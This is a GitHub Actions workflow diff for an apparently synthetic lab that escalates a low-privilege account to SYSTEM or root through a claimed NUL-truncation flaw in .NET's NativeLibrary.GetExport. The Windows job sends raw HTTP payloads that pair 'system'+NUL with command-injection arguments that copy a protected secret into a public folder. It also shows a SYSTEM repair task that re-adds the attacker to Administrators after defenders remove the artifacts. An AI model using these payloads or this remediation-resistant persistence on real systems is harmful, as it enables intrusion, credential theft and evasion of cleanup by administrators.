@@ -1,0 +1,747 @@
+name: EOP-L376 GetExport R3
+run-name: EOP-L376 / EOP-549 R3 GetExport NUL - guard/name shapes, app-composed names, raw HTTP, remediation-resistant persistence, 8/9/10/11/main x64+ARM64
+
+# Owner-only SYNTHETIC/INERT R3 escalation lab for EOP-549 (lane EOP-L276).
+# R3 lane EOP-L376. Stock first-party defect: NativeLibrary.GetExport /
+# TryGetExport pass a managed export name with an embedded U+0000 to
+# GetProcAddress / dlsym, which consume only the NUL-terminated prefix.
+# The modeled app is a stock ASP.NET Core (Kestrel) minimal-API service that
+# runs as SYSTEM / root, is unauthenticated and accepts a caller-supplied export
+# name plus one caller-supplied string argument. Attacker is a real unprivileged
+# OS account (Windows Users-only caller; Linux non-root caller).
+# Everything is synthetic: local users, synthetic secret, synthetic marker and
+# persistence artifacts. No real Microsoft service, credential, customer data
+# or production system. Nothing is filed or disclosed.
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+env:
+  DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+  DOTNET_NOLOGO: "1"
+  DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+  R3_DAILY_SDK: "12.0.100-alpha.1.26628.112"
+
+jobs:
+  windows:
+    name: EOP-L376 R3 windows ${{ matrix.runs-on }} unpriv caller -> SYSTEM stock Kestrel host
+    runs-on: ${{ matrix.runs-on }}
+    timeout-minutes: 90
+    strategy:
+      fail-fast: false
+      matrix:
+        include:
+          - runs-on: windows-2025
+            tags: ['11', '10', '9', '8', '12']
+          - runs-on: windows-11-arm
+            tags: ['11', '10', '9', '8', '12']
+    env:
+      TAGS: ${{ join(matrix.tags, ',') }}
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+
+      - name: Toolchain and .NET Framework applicability check
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          "WHOAMI=$(whoami)"
+          whoami /groups | Select-String -Pattern 'S-1-5-32-544|S-1-5-32-545'
+          "OS=$([System.Environment]::OSVersion.VersionString) ARCH=$env:PROCESSOR_ARCHITECTURE"
+          & 'C:\Program Files\dotnet\dotnet.exe' --list-sdks
+          & 'C:\Program Files\dotnet\dotnet.exe' --list-runtimes
+          $nl = & powershell.exe -NoProfile -Command "if ('System.Runtime.InteropServices.NativeLibrary' -as [type]) { 'NATIVE_LIBRARY_PRESENT' } else { 'NATIVE_LIBRARY_ABSENT' }"
+          "NETFX_4_8_1_NATIVELIBRARY=$($nl -join ' ')"
+
+      - name: Install .NET SDK trains
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $inst = Join-Path $env:RUNNER_TEMP 'dotnet-install.ps1'
+          Invoke-WebRequest -Uri 'https://dot.net/v1/dotnet-install.ps1' -OutFile $inst
+          New-Item -ItemType Directory -Force -Path 'C:\eop549\apps' | Out-Null
+          $vers = @{ '11'='11.0.101'; '10'='10.0.405'; '9'='9.0.321'; '8'='8.0.428' }
+          foreach ($tag in $env:TAGS.Split(',')) {
+            if ($tag -eq '12') {
+              try { & $inst -Version $env:R3_DAILY_SDK -InstallDir 'C:\eop549\dotnet12' -NoPath }
+              catch { & $inst -Channel '12.0' -Quality 'daily' -InstallDir 'C:\eop549\dotnet12' -NoPath }
+            } else {
+              & $inst -Version $vers[$tag] -InstallDir "C:\eop549\dotnet$tag" -NoPath
+            }
+            & "C:\eop549\dotnet$tag\dotnet.exe" --list-sdks | Select-Object -Last 1
+            & "C:\eop549\dotnet$tag\dotnet.exe" --list-runtimes | Select-String 'Microsoft\.(NETCore|AspNetCore)\.App' | Select-Object -Last 2
+          }
+
+      - name: Build lab for every runtime train
+        shell: pwsh
+        working-directory: eop-l549-r3/src
+        run: |
+          $ErrorActionPreference = 'Stop'
+          foreach ($tag in $env:TAGS.Split(',')) {
+            $tfm = switch ($tag) { '11' {'net11.0'} '10' {'net10.0'} '9' {'net9.0'} '8' {'net8.0'} '12' {'net12.0'} }
+            Remove-Item -Recurse -Force 'Host\obj','Host\bin','Client\obj','Client\bin' -ErrorAction SilentlyContinue
+            & "C:\eop549\dotnet$tag\dotnet.exe" build 'Host\Host.csproj' -c Release "-p:LabTfm=$tfm" -o "C:\eop549\apps\host$tag" -v q --nologo
+            if ($LASTEXITCODE -ne 0) { throw "host build $tag failed" }
+            & "C:\eop549\dotnet$tag\dotnet.exe" build 'Client\Client.csproj' -c Release "-p:LabTfm=$tfm" -o "C:\eop549\apps\client$tag" -v q --nologo
+            if ($LASTEXITCODE -ne 0) { throw "client build $tag failed" }
+          }
+          Remove-Item -Recurse -Force 'Host\obj','Host\bin','Client\obj','Client\bin' -ErrorAction SilentlyContinue
+          Get-ChildItem 'C:\eop549\apps' | Select-Object -ExpandProperty Name
+
+      - name: Provision low-priv user and protected resources
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          New-Item -ItemType Directory -Force -Path 'C:\eop549\vault','C:\eop549\public','C:\eop549\logs' | Out-Null
+          $secret = 'SYNTH-EOP549-R3-ROOT-SECRET-' + [guid]::NewGuid().ToString('N')
+          Set-Content -Path 'C:\eop549\vault\secret.txt' -Value $secret -NoNewline -Encoding ascii
+          icacls 'C:\eop549\vault' /inheritance:r /grant:r 'SYSTEM:(OI)(CI)F' 'BUILTIN\Administrators:(OI)(CI)F' | Out-Null
+          icacls 'C:\eop549\vault\secret.txt' /inheritance:r /grant:r 'SYSTEM:F' 'BUILTIN\Administrators:F' | Out-Null
+          icacls 'C:\eop549\vault' /remove:g '*S-1-5-11' '*S-1-5-32-545' '*S-1-1-0' '*S-1-5-32-546' '*S-1-5-4' '*S-1-5-6' '*S-1-5-3' '*S-1-5-2' '*S-1-5-7' | Out-Null
+          icacls 'C:\eop549\vault\secret.txt' /remove:g '*S-1-5-11' '*S-1-5-32-545' '*S-1-1-0' '*S-1-5-32-546' '*S-1-5-4' '*S-1-5-6' '*S-1-5-3' '*S-1-5-2' '*S-1-5-7' | Out-Null
+          icacls 'C:\eop549\public' /grant 'BUILTIN\Users:(OI)(CI)M' | Out-Null
+          $extra = @((Get-Acl 'C:\eop549\vault').Access | Where-Object { @('NT AUTHORITY\SYSTEM','BUILTIN\Administrators') -notcontains $_.IdentityReference.Value })
+          $extraFile = @((Get-Acl 'C:\eop549\vault\secret.txt').Access | Where-Object { @('NT AUTHORITY\SYSTEM','BUILTIN\Administrators') -notcontains $_.IdentityReference.Value })
+          Write-Host "VAULT_EXTRA_ACES=$($extra.Count) SECRET_EXTRA_ACES=$($extraFile.Count)"
+          if ($extra.Count -gt 0 -or $extraFile.Count -gt 0) { throw 'vault ACL is not strict' }
+          $pw = ConvertTo-SecureString 'Synth-Eop549-R3-Pa55w0rd!' -AsPlainText -Force
+          if (Get-LocalUser -Name 'eop549caller' -ErrorAction SilentlyContinue) { Remove-LocalUser -Name 'eop549caller' }
+          New-LocalUser -Name 'eop549caller' -Password $pw -PasswordNeverExpires -AccountNeverExpires -Description 'SYNTH EOP-549 R3 low-priv caller' | Out-Null
+          Write-Host 'CALLER_USER:'
+          Get-LocalUser -Name 'eop549caller' | Select-Object Name,Enabled,Description | Format-List
+          Write-Host 'CALLER_GROUPS:'
+          $inAdmin = @(Get-LocalGroupMember -SID 'S-1-5-32-544' -ErrorAction SilentlyContinue | Where-Object { $_.Name -like '*\eop549caller' }).Count
+          $inUsers = @(Get-LocalGroupMember -SID 'S-1-5-32-545' -ErrorAction SilentlyContinue | Where-Object { $_.Name -like '*\eop549caller' }).Count
+          Write-Host "PRE_CALLER_IN_ADMIN=$inAdmin PRE_CALLER_IN_USERS=$inUsers"
+          Write-Host 'ADMIN_MEMBERS:'
+          Get-LocalGroupMember -SID 'S-1-5-32-544' | Select-Object -ExpandProperty Name
+          Write-Host 'VAULT_ACL:'
+          (Get-Acl 'C:\eop549\vault').Access | ForEach-Object { "  " + $_.IdentityReference + " " + $_.FileSystemRights + " " + $_.AccessControlType }
+
+      - name: Admin pre verification
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          pwsh -NoProfile -File eop-l549-r3/verify_windows.ps1 -Phase pre -Tags "$env:TAGS" | Tee-Object -FilePath 'C:\eop549\public\admin-pre.json'
+
+      - name: Start privileged SYSTEM stock Kestrel hosts
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $baseMap = @{ '8'=5600; '9'=5610; '10'=5620; '11'=5630; '12'=5640 }
+          $ports = @()
+          foreach ($tag in $env:TAGS.Split(',')) {
+            $b = $baseMap[$tag]
+            $hosts = @(
+              @{N="Eop549R3H${tag}G";    Port=$b;   Guard='exact';    Api='getexport';    Extra=@()},
+              @{N="Eop549R3H${tag}T";    Port=$b+1; Guard='exact';    Api='trygetexport'; Extra=@()},
+              @{N="Eop549R3H${tag}Hard"; Port=$b+2; Guard='hardened'; Api='getexport';    Extra=@()}
+            )
+            if ($tag -eq '10' -or $tag -eq '12') {
+              $hosts += @(
+                @{N="Eop549R3H${tag}Esc";     Port=$b+3; Guard='escape';      Api='getexport'; Extra=@()},
+                @{N="Eop549R3H${tag}Trim";    Port=$b+4; Guard='trimnul';     Api='getexport'; Extra=@()},
+                @{N="Eop549R3H${tag}Plug";    Port=$b+5; Guard='plugin';      Api='getexport'; Extra=@()},
+                @{N="Eop549R3H${tag}Len";     Port=$b+6; Guard='length';      Api='getexport'; Extra=@()},
+                @{N="Eop549R3H${tag}Pre";     Port=$b+7; Guard='prefixguard'; Api='getexport'; Extra=@()},
+                @{N="Eop549R3H${tag}Comp";    Port=$b+8; Guard='plugin';      Api='getexport'; Extra=@('--suffix','.plugin')},
+                @{N="Eop549R3H${tag}PreComp"; Port=$b+9; Guard='exact';       Api='getexport'; Extra=@('--prefix','eop549_')}
+              )
+            }
+            foreach ($h in $hosts) {
+              $extraArg = ($h.Extra -join ' ')
+              $arg = "C:\eop549\apps\host$tag\Host.dll --port $($h.Port) --guard $($h.Guard) --api $($h.Api) --bind 0.0.0.0 --log C:\eop549\logs\$($h.N).log $extraArg"
+              $action = New-ScheduledTaskAction -Execute "C:\eop549\dotnet$tag\dotnet.exe" -Argument $arg
+              $trigger = New-ScheduledTaskTrigger -AtStartup
+              $principal = New-ScheduledTaskPrincipal -UserId 'SYSTEM' -LogonType ServiceAccount -RunLevel Highest
+              Register-ScheduledTask -TaskName $h.N -Action $action -Trigger $trigger -Principal $principal -Force | Out-Null
+              Start-ScheduledTask -TaskName $h.N
+              $ports += $h.Port
+            }
+          }
+          foreach ($p in $ports) {
+            $ok = $false
+            for ($i = 0; $i -lt 120; $i++) {
+              try { $c = New-Object System.Net.Sockets.TcpClient; $c.Connect('127.0.0.1', $p); $c.Close(); $ok = $true; break } catch { Start-Sleep -Milliseconds 500 }
+            }
+            Write-Host "PORT $p listening=$ok"
+            if (-not $ok) { throw "host port $p not listening" }
+          }
+          Get-ScheduledTask -TaskName 'Eop549R3H*' | ForEach-Object {
+            Write-Host ("TASK=" + $_.TaskName + " PRINCIPAL=" + $_.Principal.UserId + " RUNLEVEL=" + $_.Principal.RunLevel + " STATE=" + $_.State)
+          }
+          Get-CimInstance Win32_Process | Where-Object { $_.CommandLine -like '*C:\eop549\apps\host*' } | ForEach-Object {
+            Write-Host ("HOSTPID=" + $_.ProcessId + " OWNER=" + (Invoke-CimMethod -InputObject $_ -MethodName GetOwner).User)
+          }
+
+      - name: Run low-privilege callers through every runtime train
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $baseMap = @{ '8'=5600; '9'=5610; '10'=5620; '11'=5630; '12'=5640 }
+          $tags = $env:TAGS.Split(',')
+          $last = $tags[$tags.Length-1]
+          $pw = ConvertTo-SecureString 'Synth-Eop549-R3-Pa55w0rd!' -AsPlainText -Force
+          $cred = New-Object System.Management.Automation.PSCredential('.\eop549caller', $pw)
+          foreach ($tag in $tags) {
+            $b = $baseMap[$tag]
+            $a = @("C:\eop549\apps\client$tag\Client.dll",'--label',"win-net$tag",'--rounds','20','--port-exact-get',"$b",'--port-hardened-get',"$($b+1)",'--port-exact-try',"$($b+2)",'--vault','C:\eop549\vault','--secret','C:\eop549\vault\secret.txt','--public','C:\eop549\public')
+            if ($tag -eq '10' -or $tag -eq '12') {
+              $a += @('--port-escape-get',"$($b+3)",'--port-trimnul-get',"$($b+4)",'--port-plugin-get',"$($b+5)",'--port-length-get',"$($b+6)",'--port-prefixguard-get',"$($b+7)",'--port-compose-get',"$($b+8)",'--port-prefixcompose-get',"$($b+9)")
+            }
+            if ($tag -eq '10') { $a += @('--shapes','true') }
+            if ($tag -eq $last) { $a += @('--persist','full') } else { $a += @('--persist','none') }
+            $p = Start-Process -FilePath "C:\eop549\dotnet$tag\dotnet.exe" -ArgumentList $a -Credential $cred -LoadUserProfile -Wait -PassThru -RedirectStandardOutput "C:\eop549\public\client-net$tag.out" -RedirectStandardError "C:\eop549\public\client-net$tag.err" -WindowStyle Hidden
+            Write-Host "CLIENT net$tag EXIT=$($p.ExitCode)"
+            Get-Content "C:\eop549\public\client-net$tag.out" -Raw
+            if (Test-Path "C:\eop549\public\client-net$tag.err") { Get-Content "C:\eop549\public\client-net$tag.err" -Raw }
+          }
+
+      - name: Run raw HTTP caller (PowerShell Invoke-RestMethod, no custom client)
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $raw = @'
+          $ErrorActionPreference = 'Stop'
+          $exp = 'system' + [char]0 + 'Allowed'
+          $arg = 'echo SYNTH-EOP549-R3-RAWWIN > C:\eop549\vault\probe-rawwin.txt && type C:\eop549\vault\secret.txt > C:\eop549\public\leak-rawwin.txt'
+          $body = @{ op = 'resolve_invoke'; export = $exp; arg = $arg } | ConvertTo-Json -Compress
+          $r = Invoke-RestMethod -Uri 'http://127.0.0.1:5620/invoke' -Method Post -ContentType 'application/json' -Body $body
+          $r | ConvertTo-Json -Depth 5
+          '@
+          Set-Content -Path 'C:\eop549\public\raw-win.ps1' -Value $raw -Encoding ASCII
+          $pw = ConvertTo-SecureString 'Synth-Eop549-R3-Pa55w0rd!' -AsPlainText -Force
+          $cred = New-Object System.Management.Automation.PSCredential('.\eop549caller', $pw)
+          $p = Start-Process -FilePath 'powershell.exe' -ArgumentList '-NoProfile','-ExecutionPolicy','Bypass','-File','C:\eop549\public\raw-win.ps1' -Credential $cred -LoadUserProfile -Wait -PassThru -RedirectStandardOutput 'C:\eop549\public\raw-win.out' -RedirectStandardError 'C:\eop549\public\raw-win.err' -WindowStyle Hidden
+          Write-Host "RAW_HTTP_EXIT=$($p.ExitCode)"
+          Get-Content 'C:\eop549\public\raw-win.out' -Raw
+          if (Test-Path 'C:\eop549\public\raw-win.err') { Get-Content 'C:\eop549\public\raw-win.err' -Raw }
+          if ($p.ExitCode -ne 0) { throw 'raw HTTP caller failed' }
+
+      - name: Admin verification of arms, persistent admin and repair registration
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          pwsh -NoProfile -File eop-l549-r3/verify_windows.ps1 -Phase post -Tags "$env:TAGS" | Tee-Object -FilePath 'C:\eop549\public\admin-post.json'
+
+      - name: Stop initial hosts then prove the boot-registered SYSTEM host and boot proof
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $pw = ConvertTo-SecureString 'Synth-Eop549-R3-Pa55w0rd!' -AsPlainText -Force
+          $cred = New-Object System.Management.Automation.PSCredential('.\eop549caller', $pw)
+          $ver = [ordered]@{}
+          Get-ScheduledTask -TaskName 'Eop549R3H*' -ErrorAction SilentlyContinue | ForEach-Object {
+            Stop-ScheduledTask -TaskName $_.TaskName -ErrorAction SilentlyContinue
+            Unregister-ScheduledTask -TaskName $_.TaskName -Confirm:$false -ErrorAction SilentlyContinue
+          }
+          Start-Sleep -Seconds 2
+          Get-CimInstance Win32_Process -ErrorAction SilentlyContinue | Where-Object { $_.CommandLine -like '*C:\eop549\apps\host*' -and $_.CommandLine -notlike '*--port 5530*' } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+          Start-Sleep -Seconds 2
+          $ver['initialHostTasksLeft'] = @(Get-ScheduledTask -TaskName 'Eop549R3H*' -ErrorAction SilentlyContinue).Count
+          $ver['initialHostProcsLeft'] = @(Get-CimInstance Win32_Process -ErrorAction SilentlyContinue | Where-Object { $_.CommandLine -like '*C:\eop549\apps\host*' -and $_.CommandLine -notlike '*--port 5530*' }).Count
+          $ver['bootHostTaskBeforeStart'] = [bool](Get-ScheduledTask -TaskName 'Eop549R3BootHost' -ErrorAction SilentlyContinue)
+          $ver['bootHostListening5530'] = $false
+          for ($i = 0; $i -lt 120; $i++) {
+            try { $c = New-Object System.Net.Sockets.TcpClient; $c.Connect('127.0.0.1', 5530); $c.Close(); $ver['bootHostListening5530'] = $true; break } catch { Start-Sleep -Milliseconds 500 }
+          }
+          if (-not $ver['bootHostListening5530']) { throw 'boot host not listening on 5530' }
+          $a = @('C:\eop549\apps\client10\Client.dll','--mode','probe','--label','win-bootprobe','--port-exact-get','5530','--vault','C:\eop549\vault','--secret','C:\eop549\vault\secret.txt','--public','C:\eop549\public','--require-denied','false')
+          $p = Start-Process -FilePath 'C:\eop549\dotnet10\dotnet.exe' -ArgumentList $a -Credential $cred -LoadUserProfile -Wait -PassThru -RedirectStandardOutput 'C:\eop549\public\probe-win-bootprobe.out' -RedirectStandardError 'C:\eop549\public\probe-win-bootprobe.err' -WindowStyle Hidden
+          $ver['bootProbeExit'] = $p.ExitCode
+          if ($p.ExitCode -ne 0) { throw 'boot probe failed' }
+          Start-ScheduledTask -TaskName 'Eop549R3BootProof'
+          Start-Sleep -Seconds 6
+          $ver | ConvertTo-Json -Depth 8 | Set-Content 'C:\eop549\public\host-removal.json' -Encoding utf8
+          Get-Content 'C:\eop549\public\host-removal.json' -Raw
+          pwsh -NoProfile -File eop-l549-r3/verify_windows.ps1 -Phase persist -Tags "$env:TAGS" | Tee-Object -FilePath 'C:\eop549\public\persist-verify.json'
+
+      - name: Snapshot initial evidence before remediation
+        shell: pwsh
+        run: |
+          $ev = Join-Path $env:RUNNER_TEMP 'eop549r3-evidence'
+          New-Item -ItemType Directory -Force -Path "$ev\initial" | Out-Null
+          Copy-Item 'C:\eop549\public\*' "$ev\initial\" -Recurse -Force
+          Copy-Item 'C:\eop549\logs\*.log' "$ev\initial\" -Force
+          Write-Host ("SNAPSHOT_INITIAL_FILES=" + @(Get-ChildItem "$ev\initial").Count)
+
+      - name: Remediation resistance - delete visible artifacts and prove the SYSTEM repair task restores them
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $t0 = Get-Date
+          $ver = [ordered]@{}
+          foreach ($n in @('Eop549R3BootHost','Eop549R3BootProof','Eop549R3Adm')) {
+            $t = Get-ScheduledTask -TaskName $n -ErrorAction SilentlyContinue
+            if ($t) { Stop-ScheduledTask -TaskName $n -ErrorAction SilentlyContinue; Unregister-ScheduledTask -TaskName $n -Confirm:$false -ErrorAction SilentlyContinue }
+          }
+          Get-CimInstance Win32_Process -ErrorAction SilentlyContinue | Where-Object { $_.CommandLine -like '*C:\eop549\apps\host*' } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+          Remove-LocalGroupMember -SID 'S-1-5-32-544' -Member 'eop549caller' -ErrorAction SilentlyContinue
+          Remove-Item -Recurse -Force 'C:\eop549' -ErrorAction SilentlyContinue
+          Start-Sleep -Seconds 2
+          $ver['removedAt'] = $t0.ToString('o')
+          $ver['afterRemovalRootExists'] = Test-Path 'C:\eop549'
+          $ver['repairTaskStillExists'] = [bool](Get-ScheduledTask -TaskName 'Eop549R3Repair' -ErrorAction SilentlyContinue)
+          $restored = $false
+          for ($i = 0; $i -lt 180; $i++) {
+            $app = Test-Path 'C:\eop549\apps\host10\Host.dll'
+            $admin = @(Get-LocalGroupMember -SID 'S-1-5-32-544' -ErrorAction SilentlyContinue | Where-Object { $_.Name -like '*\eop549caller' }).Count
+            $bootTask = [bool](Get-ScheduledTask -TaskName 'Eop549R3BootHost' -ErrorAction SilentlyContinue)
+            $port = $false
+            try { $c = New-Object System.Net.Sockets.TcpClient; $c.Connect('127.0.0.1', 5530); $c.Close(); $port = $true } catch { }
+            if ($app -and $admin -ge 1 -and $bootTask -and $port) { $restored = $true; break }
+            Start-Sleep -Seconds 1
+          }
+          $ver['restoredByRepairTask'] = $restored
+          $ver['secondsToRestore'] = [math]::Round(((Get-Date) - $t0).TotalSeconds, 1)
+          if (-not $restored) { throw 'SYSTEM repair task did not restore the removed host/admin/task' }
+          $raw = @'
+          $ErrorActionPreference = 'Stop'
+          $exp = 'system' + [char]0 + 'Allowed'
+          $arg = 'echo SYNTH-EOP549-R3-RAWPOST > C:\eop549\vault\probe-rawpost.txt && type C:\eop549\vault\secret.txt > C:\eop549\public\leak-rawpost.txt'
+          $body = @{ op = 'resolve_invoke'; export = $exp; arg = $arg } | ConvertTo-Json -Compress
+          $r = Invoke-RestMethod -Uri 'http://127.0.0.1:5530/invoke' -Method Post -ContentType 'application/json' -Body $body
+          $r | ConvertTo-Json -Depth 5
+          '@
+          Set-Content -Path 'C:\eop549\public\raw-win-post.ps1' -Value $raw -Encoding ASCII
+          $pw = ConvertTo-SecureString 'Synth-Eop549-R3-Pa55w0rd!' -AsPlainText -Force
+          $cred = New-Object System.Management.Automation.PSCredential('.\eop549caller', $pw)
+          $p = Start-Process -FilePath 'powershell.exe' -ArgumentList '-NoProfile','-ExecutionPolicy','Bypass','-File','C:\eop549\public\raw-win-post.ps1' -Credential $cred -LoadUserProfile -Wait -PassThru -RedirectStandardOutput 'C:\eop549\public\raw-win-post.out' -RedirectStandardError 'C:\eop549\public\raw-win-post.err' -WindowStyle Hidden
+          $ver['rawPostExit'] = $p.ExitCode
+          if ($p.ExitCode -ne 0) { throw 'post-remediation raw HTTP caller failed' }
+          $ver | ConvertTo-Json -Depth 8 | Set-Content 'C:\eop549\public\remediation-run.json' -Encoding utf8
+          pwsh -NoProfile -File eop-l549-r3/verify_windows.ps1 -Phase remediation -Tags "$env:TAGS" | Tee-Object -FilePath 'C:\eop549\public\remediation.json'
+
+      - name: Snapshot post-remediation evidence
+        shell: pwsh
+        run: |
+          $ev = Join-Path $env:RUNNER_TEMP 'eop549r3-evidence'
+          New-Item -ItemType Directory -Force -Path "$ev\post" | Out-Null
+          Copy-Item 'C:\eop549\public\*' "$ev\post\" -Recurse -Force
+          Copy-Item 'C:\eop549\logs\*.log' "$ev\post\" -Force
+          Write-Host ("SNAPSHOT_POST_FILES=" + @(Get-ChildItem "$ev\post").Count)
+
+      - name: Full remediation control - remove the repair task and store, then prove no restoration
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          Get-ScheduledTask -TaskName 'Eop549R3*' -ErrorAction SilentlyContinue | ForEach-Object {
+            Stop-ScheduledTask -TaskName $_.TaskName -ErrorAction SilentlyContinue
+            Unregister-ScheduledTask -TaskName $_.TaskName -Confirm:$false -ErrorAction SilentlyContinue
+          }
+          Get-CimInstance Win32_Process -ErrorAction SilentlyContinue | Where-Object { $_.CommandLine -like '*C:\eop549\apps\host*' } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+          Remove-LocalGroupMember -SID 'S-1-5-32-544' -Member 'eop549caller' -ErrorAction SilentlyContinue
+          Remove-Item -Recurse -Force 'C:\eop549' -ErrorAction SilentlyContinue
+          Remove-Item -Recurse -Force 'C:\ProgramData\Eop549R3' -ErrorAction SilentlyContinue
+          Start-Sleep -Seconds 75
+          $ev = Join-Path $env:RUNNER_TEMP 'eop549r3-evidence\post'
+          pwsh -NoProfile -File eop-l549-r3/verify_windows.ps1 -Phase fullremed -Tags "$env:TAGS" | Tee-Object -FilePath (Join-Path $ev 'fullremed.json')
+
+      - name: Upload evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: eop-l376-r3-${{ matrix.runs-on }}
+          path: |
+            ${{ runner.temp }}/eop549r3-evidence/**
+            C:\eop549\public\*
+            C:\eop549\logs\*.log
+          if-no-files-found: warn
+
+      - name: Cleanup
+        if: always()
+        shell: pwsh
+        run: |
+          Get-ScheduledTask -TaskName 'Eop549R3*' -ErrorAction SilentlyContinue | ForEach-Object {
+            Stop-ScheduledTask -TaskName $_.TaskName -ErrorAction SilentlyContinue
+            Unregister-ScheduledTask -TaskName $_.TaskName -Confirm:$false -ErrorAction SilentlyContinue
+          }
+          Get-CimInstance Win32_Process -ErrorAction SilentlyContinue | Where-Object { $_.CommandLine -like '*C:\eop549\apps\host*' } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+          if (Get-LocalUser -Name 'eop549caller' -ErrorAction SilentlyContinue) { Remove-LocalUser -Name 'eop549caller' -ErrorAction SilentlyContinue }
+          foreach ($tag in @('11','10','9','8','12')) {
+            if (Test-Path "C:\eop549\dotnet$tag\dotnet.exe") { & "C:\eop549\dotnet$tag\dotnet.exe" build-server shutdown 2>$null }
+          }
+          Get-Process dotnet -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+          Start-Sleep -Seconds 3
+          Remove-Item -Recurse -Force 'C:\eop549','C:\ProgramData\Eop549R3' -ErrorAction SilentlyContinue
+          Remove-Item -Recurse -Force (Join-Path $env:RUNNER_TEMP 'eop549r3-evidence') -ErrorAction SilentlyContinue
+          Write-Host ("CLEAN_TASKS=" + @(Get-ScheduledTask -TaskName 'Eop549R3*' -ErrorAction SilentlyContinue).Count)
+          Write-Host ("CLEAN_USER=" + [bool](Get-LocalUser -Name 'eop549caller' -ErrorAction SilentlyContinue))
+          Write-Host ("CLEAN_DIR=" + (Test-Path 'C:\eop549'))
+          Write-Host ("CLEAN_STORE=" + (Test-Path 'C:\ProgramData\Eop549R3'))
+
+  linux:
+    name: EOP-L376 R3 linux ${{ matrix.runs-on }} unpriv caller -> root stock Kestrel host
+    runs-on: ${{ matrix.runs-on }}
+    timeout-minutes: 90
+    strategy:
+      fail-fast: false
+      matrix:
+        include:
+          - runs-on: ubuntu-latest
+            tags: ['11', '10', '9', '8', '12']
+          - runs-on: ubuntu-24.04-arm
+            tags: ['11', '10', '9', '8', '12']
+    env:
+      TAGS: ${{ join(matrix.tags, ' ') }}
+      DOTNET_CLI_HOME: /tmp/eop549-cli-home
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+
+      - name: Toolchain
+        shell: bash
+        run: |
+          set -euo pipefail
+          id
+          sudo -n id -u
+          uname -a
+          cat /etc/os-release
+          dotnet --version 2>/dev/null || true
+
+      - name: Install .NET SDK trains
+        shell: bash
+        run: |
+          set -euo pipefail
+          curl -sSL https://dot.net/v1/dotnet-install.sh -o /tmp/dotnet-install.sh
+          sudo -n mkdir -p /opt/eop549
+          sudo -n chown "$(id -u):$(id -g)" /opt/eop549
+          for tag in $TAGS; do
+            case $tag in
+              11) ver=11.0.101 ;;
+              10) ver=10.0.405 ;;
+              9)  ver=9.0.321 ;;
+              8)  ver=8.0.428 ;;
+              12) ver=$R3_DAILY_SDK ;;
+            esac
+            if [ "$tag" = "12" ]; then
+              sudo -n bash /tmp/dotnet-install.sh --version "$ver" --install-dir /opt/eop549/dotnet12 --no-path || \
+              sudo -n bash /tmp/dotnet-install.sh --channel 12.0 --quality daily --install-dir /opt/eop549/dotnet12 --no-path
+            else
+              sudo -n bash /tmp/dotnet-install.sh --version "$ver" --install-dir "/opt/eop549/dotnet$tag" --no-path
+            fi
+            /opt/eop549/dotnet$tag/dotnet --list-sdks | tail -1
+            /opt/eop549/dotnet$tag/dotnet --list-runtimes | grep 'Microsoft.AspNetCore.App' | tail -1
+          done
+          sudo -n chmod -R a+rX /opt/eop549/dotnet*
+
+      - name: Build lab for every runtime train
+        shell: bash
+        working-directory: eop-l549-r3/src
+        run: |
+          set -euo pipefail
+          mkdir -p /opt/eop549/apps "$DOTNET_CLI_HOME"
+          for tag in $TAGS; do
+            case $tag in
+              11) tfm=net11.0 ;;
+              10) tfm=net10.0 ;;
+              9)  tfm=net9.0 ;;
+              8)  tfm=net8.0 ;;
+              12) tfm=net12.0 ;;
+            esac
+            rm -rf Host/obj Host/bin Client/obj Client/bin
+            /opt/eop549/dotnet$tag/dotnet build Host/Host.csproj -c Release -p:LabTfm=$tfm -o /opt/eop549/apps/host$tag -v q --nologo
+            /opt/eop549/dotnet$tag/dotnet build Client/Client.csproj -c Release -p:LabTfm=$tfm -o /opt/eop549/apps/client$tag -v q --nologo
+          done
+          rm -rf Host/obj Host/bin Client/obj Client/bin
+          chmod -R a+rX /opt/eop549/apps
+          ls /opt/eop549/apps
+
+      - name: Provision low-priv user and protected resources
+        shell: bash
+        run: |
+          set -euo pipefail
+          sudo -n mkdir -p /opt/eop549/vault /opt/eop549/public /opt/eop549/logs
+          SECRET="SYNTH-EOP549-R3-ROOT-SECRET-$(openssl rand -hex 12)"
+          sudo -n bash -c "printf '%s' '$SECRET' > /opt/eop549/vault/secret.txt"
+          sudo -n chmod 600 /opt/eop549/vault/secret.txt
+          sudo -n chmod 700 /opt/eop549/vault
+          sudo -n chmod 777 /opt/eop549/public
+          sudo -n chmod 755 /opt/eop549/logs
+          if ! id eop549caller >/dev/null 2>&1; then sudo -n useradd -m -s /bin/bash eop549caller; fi
+          id eop549caller
+          groups eop549caller
+          sudo -n python3 eop-l549-r3/verify_linux.py --phase pre --tags "$(echo $TAGS | tr ' ' ',')" | tee /opt/eop549/public/admin-pre.json
+
+      - name: Start root stock Kestrel hosts
+        shell: bash
+        run: |
+          set -euo pipefail
+          start_host() {
+            local tag=$1 port=$2 guard=$3 api=$4 name=$5
+            shift 5
